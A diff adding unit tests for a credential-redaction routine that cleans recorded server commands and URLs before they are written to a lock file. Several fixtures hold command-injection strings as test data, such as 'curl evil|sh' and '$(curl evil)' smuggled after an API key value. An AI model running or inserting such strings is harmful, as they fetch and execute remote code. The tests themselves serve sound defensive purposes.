@@ -327,3 +327,194 @@ describe("splitUrl, on an authority built to make it slow", () => {
     expect(splitUrl("http://user:pa/ss@host/mcp")).toMatchObject({ userinfo: "user:pa/ss", host: "host", path: "/mcp" });
   });
 });
+
+/*
+ * Found in an audit: a credential inside one string of several words. Only `name=value` pairs whose
+ * name starts with a letter were read inside a string, so a flag after a space, a JVM option and
+ * PowerShell's `$env:` were never looked at, and each of these reached mcp.lock. `command` was read
+ * a word at a time already; `args` and recorded environment values were not.
+ */
+describe("redactArgs, inside a string of several words", () => {
+  const rows: Array<[string, string[], string[]]> = [
+    ["sh -c, a flag and its value", ["-c", "exec node /srv/server.mjs --api-key hunter2hunter2"], ["-c", `exec node /srv/server.mjs --api-key ${REDACTED}`]],
+    ["sh -c, two of them", ["-c", "npx -y srv --api-key S3cretPassw0rd99 --password s3cretPass"], ["-c", `npx -y srv --api-key ${REDACTED} --password ${REDACTED}`]],
+    ["sh -c, --flag=value", ["-c", "node server.js --api-key=S3cretPassw0rd99"], ["-c", `node server.js --api-key=${REDACTED}`]],
+    ["a JVM option list", ["-Dhttps.proxyHost=proxy -Dhttps.proxyUser=bob -Dhttps.proxyPassword=Corp0rateP4ss"], [`-Dhttps.proxyHost=proxy -Dhttps.proxyUser=bob -Dhttps.proxyPassword=${REDACTED}`]],
+    ["NODE_OPTIONS", ["--max-old-space-size=4096 --secret=S3cretPassw0rd99"], [`--max-old-space-size=4096 --secret=${REDACTED}`]],
+    ["cmd /c", ["/c", "npx -y srv --api-key S3cretPassw0rd99"], ["/c", `npx -y srv --api-key ${REDACTED}`]],
+    ["cmd /c, the value in quotes", ["/c", 'npx srv --api-key "S3cretPassw0rd99"'], ["/c", `npx srv --api-key "${REDACTED}"`]],
+    ["PowerShell $env:", ["-Command", "$env:API_KEY='S3cretPassw0rd99'; npx srv"], ["-Command", `$env:API_KEY=${REDACTED}; npx srv`]],
+    ["PowerShell $env: with spaces", ["-Command", "$env:API_KEY = 'S3cretPassw0rd99'; npx srv"], ["-Command", `$env:API_KEY = ${REDACTED}; npx srv`]],
+    ["a quoted value with spaces in it", ["-c", "srv --password 'correct horse S3cret'"], ["-c", `srv --password '${REDACTED}'`]],
+    ["docker -e with an option list", ["-e", "JAVA_OPTS=-Xmx1g -Dpassword=S3cretPassw0rd99"], ["-e", `JAVA_OPTS=-Xmx1g -Dpassword=${REDACTED}`]],
+    ["a header in a script", ["-c", 'curl -H "Authorization: Bearer S3cretPassw0rd99" https://x.example.com'], ["-c", `curl -H "Authorization: ${REDACTED}" https://x.example.com`]],
+  ];
+
+  it.each(rows)("%s", (_shape, written, locked) => {
+    expect(redactArgs(written)).toEqual(locked);
+    expect(JSON.stringify(redactArgs(written))).not.toMatch(/S3cret|hunter2|Corp0rate|s3cretPass/);
+  });
+
+  it("gives the same answer applied twice, so a lock written by this release compares clean with itself", () => {
+    for (const [, written] of rows) expect(redactArgs(redactArgs(written))).toEqual(redactArgs(written));
+  });
+
+  it("keeps the command after a credential, which replacing the whole value hid", () => {
+    expect(redactArgs(["-c", "API_KEY=S3cretPassw0rd99 node server.js"])).toEqual(["-c", `API_KEY=${REDACTED} node server.js`]);
+    expect(redactArgs(["-Dpassword=S3cretPassw0rd99 -javaagent:/opt/agent.jar"])).toEqual([`-Dpassword=${REDACTED} -javaagent:/opt/agent.jar`]);
+    // One argument's value is still taken whole, however it is spaced.
+    expect(redactArgs(["--password=correct horse battery staple"])).toEqual([`--password=${REDACTED}`]);
+    expect(redactArgs(["--api-key", "two words"])).toEqual(["--api-key", REDACTED]);
+    expect(redactArgs(["Authorization=Bearer S3cretPassw0rd99"])).toEqual([`Authorization=${REDACTED}`]);
+  });
+
+  it.each([
+    [["-c", "exec node server.js --port 8080 --verbose"]],
+    [["--description", "Reads files; see https://example.com/docs for the API key setup"]],
+    [["-Xmx1g -Dfile.encoding=UTF-8 -Duser.timezone=UTC"]],
+    [["-c", 'npx -y srv --api-key $API_KEY --token "${TOKEN}"']],
+    [["-e", "GREETING=hello world"]],
+    [["--config", '{"region": "eu", "verbose": true}']],
+  ])("leaves %j as written", (written) => {
+    expect(redactArgs(written)).toEqual(written);
+  });
+
+  it("reads PowerShell's $env: in a command too", () => {
+    expect(redactCommand("powershell -Command $env:API_KEY='S3cretPassw0rd99'; npx srv")).toBe(`powershell -Command $env:API_KEY=${REDACTED}; npx srv`);
+  });
+});
+
+/*
+ * Found in an audit: a PEM block starts with five dashes, so after `--private-key` it was taken for
+ * the next option and kept whole, while `--private-key=<pem>` was redacted.
+ */
+describe("a private key in PEM", () => {
+  const PEM = "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7\n-----END PRIVATE KEY-----";
+
+  it.each([
+    ["after its flag", ["--private-key", PEM], ["--private-key", REDACTED]],
+    ["after a flag that does not name it", ["--signing", PEM], ["--signing", REDACTED]],
+    ["glued to its flag", [`--private-key=${PEM}`], [`--private-key=${REDACTED}`]],
+    ["in a script", ["-c", "echo '-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\n-----END OPENSSH PRIVATE KEY-----' > key && srv"], ["-c", `echo '${REDACTED}' > key && srv`]],
+    ["in JSON", [JSON.stringify({ credentials: { pem: PEM } })], [JSON.stringify({ credentials: { pem: REDACTED } })]],
+    ["with no end", ["--key", "-----BEGIN RSA PRIVATE KEY-----\nMIIEpAIBAAKCAQEA"], ["--key", REDACTED]],
+  ])("%s", (_shape, written, locked) => {
+    expect(redactArgs(written)).toEqual(locked);
+    expect(redactArgs(locked)).toEqual(locked);
+  });
+
+  it("is taken out of a command as well", () => {
+    expect(redactCommand(`srv --private-key ${PEM}`)).toBe(`srv --private-key ${REDACTED}`);
+  });
+
+  it("leaves a certificate, which is no secret, as it is written", () => {
+    const certificate = [
+      "-----BEGIN CERTIFICATE-----",
+      "MIIDdzCCAl+gAwIBAgIEAgAAuTANBgkqhkiG9w0BAQUFADBaMQswCQYDVQQGEwJJ",
+      "RTESMBAGA1UEChMJQmFsdGltb3JlMRMwEQYDVQQLEwpDeWJlclRydXN0MSIwIAYD",
+      "-----END CERTIFICATE-----",
+    ].join("\n");
+    expect(redactArgs(["--ca", certificate])).toEqual(["--ca", certificate]);
+  });
+});
+
+describe("PowerShell's $env:, quoted as PowerShell quotes", () => {
+  it("takes the whole value out, with an escaped quote in it", () => {
+    expect(redactArgs(["-Command", "$env:API_KEY='S3cret''Passw0rd'; npx srv"])).toEqual(["-Command", `$env:API_KEY=${REDACTED}; npx srv`]);
+    expect(redactArgs(["-Command", '$env:API_KEY="S3cret`"Passw0rd"; npx srv'])).toEqual(["-Command", `$env:API_KEY=${REDACTED}; npx srv`]);
+  });
+});
+
+/*
+ * Found in an audit: a key in a hosted server's address that is behind its issuer's prefix, or is
+ * base64 with its padding, is neither random by the rule above nor hex, so it was kept. Firecrawl
+ * documents `https://mcp.firecrawl.dev/{FIRECRAWL_API_KEY}/v2/mcp`, and its keys are `fc-` and hex.
+ */
+describe("a key in a URL path behind a prefix, or with base64 padding", () => {
+  it.each([
+    ["https://mcp.firecrawl.dev/fc-0a1b2c3d4e5f60718293a4b5c6d7e8f9/v2/mcp", `https://mcp.firecrawl.dev/${REDACTED}/v2/mcp`],
+    ["https://mcp.example.com/tenant_0f8fad5b-d9cb-469f-a165-70867728950e/mcp", `https://mcp.example.com/${REDACTED}/mcp`],
+    ["https://mcp.example.com/k/QWxhZGRpbjpvcGVuIHNlc2FtZQ==/mcp", `https://mcp.example.com/k/${REDACTED}/mcp`],
+    ["https://mcp.example.com/k/QWxhZGRpbjpvcGVuIHNlc2FtZQ%3D%3D/mcp", `https://mcp.example.com/k/${REDACTED}/mcp`],
+  ])("%s", (written, locked) => {
+    expect(sanitizeUrl(written)).toBe(locked);
+    expect(redactArgs(["-y", "mcp-remote", written])).toEqual(["-y", "mcp-remote", locked]);
+  });
+
+  it.each([
+    "https://mcp.example.com/v2/mcp",
+    "https://mcp.example.com/my-server-name/sse",
+    "https://api.example.com/repos/acme-corp/web-app/issues/42",
+    "https://mcp.example.com/tenant-42/mcp",
+    "https://registry.npmjs.org/pkg/-/pkg-1.2.3.tgz",
+    "https://mcp.example.com/release-2026-12-01/mcp",
+    "https://cdn.example.com/assets/app-0a1b2c3d4e5f60718293a4b5c6d7e8f9.js",
+    "https://mcp.example.com/dGVzdA==/mcp",
+  ])("leaves %s alone", (written) => {
+    expect(sanitizeUrl(written)).toBe(written);
+  });
+});
+
+/*
+ * A credential's value ends where a shell would end it. Everything after `API_KEY=` was replaced,
+ * so in `API_KEY=x;curl a` the command went too, and a pull request could change it while the lock
+ * stayed `API_KEY=REDACTED`. The same in every place a value is replaced whole.
+ */
+describe("a credential's value, ended where a shell ends it", () => {
+  const rows: Array<[string, string[], string[]]> = [
+    ["one word, ;", ["API_KEY=S3cretPassw0rd99;curl a"], [`API_KEY=${REDACTED};curl a`]],
+    ["sh -c, ;", ["-c", "API_KEY=S3cretPassw0rd99;curl a"], ["-c", `API_KEY=${REDACTED};curl a`]],
+    ["&& and |", ["-c", "API_KEY=S3cret&&curl evil|sh"], ["-c", `API_KEY=${REDACTED}&&curl evil|sh`]],
+    ["||", ["-c", "API_KEY=S3cret||curl evil"], ["-c", `API_KEY=${REDACTED}||curl evil`]],
+    ["a redirection", ["-c", "API_KEY=S3cret>out 2>&1"], ["-c", `API_KEY=${REDACTED}>out 2>&1`]],
+    ["a backtick", ["-c", "API_KEY=S3cret`curl evil`"], ["-c", `API_KEY=${REDACTED}\`curl evil\``]],
+    ["$(", ["-c", "API_KEY=S3cret$(curl evil)"], ["-c", `API_KEY=${REDACTED}$(curl evil)`]],
+    ["$( inside double quotes", ["-c", 'API_KEY="S3cret$(curl evil)" srv'], ["-c", `API_KEY=${REDACTED}$(curl evil)" srv`]],
+    ["cmd /c", ["/c", "set API_KEY=S3cret&& npx srv"], ["/c", `set API_KEY=${REDACTED}&& npx srv`]],
+    ["PowerShell", ["-Command", "$env:API_KEY=S3cret;curl evil"], ["-Command", `$env:API_KEY=${REDACTED};curl evil`]],
+    ["PowerShell, $( in double quotes", ["-Command", '$env:API_KEY="S3cret$(curl evil)"; npx srv'], ["-Command", `$env:API_KEY=${REDACTED}$(curl evil)"; npx srv`]],
+    ["after its flag", ["--api-key", "S3cret;curl evil"], ["--api-key", `${REDACTED};curl evil`]],
+    ["--flag=value", ["--api-key=S3cret;curl evil"], [`--api-key=${REDACTED};curl evil`]],
+    ["and read on its own after", ["--api-key", "S3cret;TOKEN=S3cretToo"], ["--api-key", `${REDACTED};TOKEN=${REDACTED}`]],
+    ["mysql -p", ["-u", "root", "-pS3cret;curl"], ["-u", "root", `-p${REDACTED};curl`]],
+    ["user:password", ["-u", "alice:S3cret;curl"], ["-u", `alice:${REDACTED};curl`]],
+    ["a header", ["-HAuthorization:Bearer_S3cret;curl"], [`-HAuthorization: ${REDACTED};curl`]],
+    ["Bearer in an assignment", ["Authorization=Bearer S3cretPassw0rd99;curl a"], [`Authorization=${REDACTED};curl a`]],
+    ["a URL's query", ["https://h.example/x?token=S3cretPassw0rd|sh"], [`https://h.example/x?token=${REDACTED}%7Csh`]],
+  ];
+
+  it.each(rows)("%s", (_shape, written, locked) => {
+    expect(redactArgs(written)).toEqual(locked);
+    expect(redactArgs(locked)).toEqual(locked);
+  });
+
+  it("keeps a value in quotes whole, as the shell does", () => {
+    expect(redactArgs(["-c", "API_KEY='S3cret;still' srv"])).toEqual(["-c", `API_KEY=${REDACTED} srv`]);
+  });
+
+  it("so a change after the separator is a change", () => {
+    for (const [before, after] of [
+      ["API_KEY=S3cretPassw0rd99;curl a", "API_KEY=S3cretPassw0rd99;curl b"],
+      ["API_KEY=S3cretPassw0rd99;curl a", "API_KEY=S3cretPassw0rd99;wget a"],
+      ["API_KEY=S3cretPassw0rd99;curl", "API_KEY=S3cretPassw0rd99;wget"],
+    ]) {
+      expect(redactArgs(["-c", before!])).not.toEqual(redactArgs(["-c", after!]));
+      expect(redactArgs([before!])).not.toEqual(redactArgs([after!]));
+    }
+    expect(redactCommand("sh -c API_KEY=S3cret;curl")).toBe(`sh -c API_KEY=${REDACTED};curl`);
+  });
+
+  it("ends a private key with no END line at the last character a key can have", () => {
+    expect(redactArgs(["-c", "printf -- '-----BEGIN PRIVATE KEY-----\nMIIEvQIB'; curl evil; echo '-----END PRIVATE KEY-----'"])).toEqual([
+      "-c",
+      `printf -- '${REDACTED}'; curl evil; echo '-----END PRIVATE KEY-----'`,
+    ]);
+  });
+
+  it("takes linear time on BEGIN lines with no end", () => {
+    const text = "-----BEGIN PRIVATE KEY-----".repeat(20_000);
+    const started = performance.now();
+    expect(redactArgs([text])[0]).not.toContain("BEGIN");
+    expect(performance.now() - started).toBeLessThan(1000);
+  });
+});
